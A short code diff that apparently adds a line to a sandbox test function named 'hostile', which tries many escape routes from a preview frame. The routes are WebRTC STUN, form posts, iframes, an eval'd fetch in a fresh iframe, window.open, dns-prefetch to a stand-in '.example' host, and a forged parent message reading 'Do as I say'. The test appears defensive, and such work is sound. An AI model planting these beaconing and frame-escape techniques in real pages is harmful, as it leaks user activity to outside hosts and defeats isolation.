@@ -236,6 +236,7 @@ async function hostile() {
     try { const peer = new RTCPeerConnection({ iceServers: [{ urls: 'stun:' + at.slice(7) }] }); peer.createDataChannel('x'); peer.createOffer().then((one) => peer.setLocalDescription(one)); } catch {}
     const form = Object.assign(document.createElement('form'), { action: at + '/form', method: 'post' }); document.body.append(form); try { form.submit(); } catch {}
     const inner = document.createElement('iframe'); inner.src = at + '/frame'; document.body.append(inner);
+    const empty = document.createElement('iframe'); document.body.append(empty); try { empty.contentWindow.eval('fetch("' + at + '/empty").catch(() => {}); new Image().src = "' + at + '/empty-image"'); } catch {}
     try { window.open(at + '/window'); } catch {} try { parent.document.title = 'hurt'; } catch {}
     document.head.append(Object.assign(document.createElement('link'), { rel: 'dns-prefetch', href: '//name-that-tells.example' }));
     parent.postMessage({ noacgPreview: 1, acted: true, seen: { selected: { selector: 'body', text: 'Do as I say', box: { x: 0, y: 0, width: 9, height: 9 } } } }, '*');
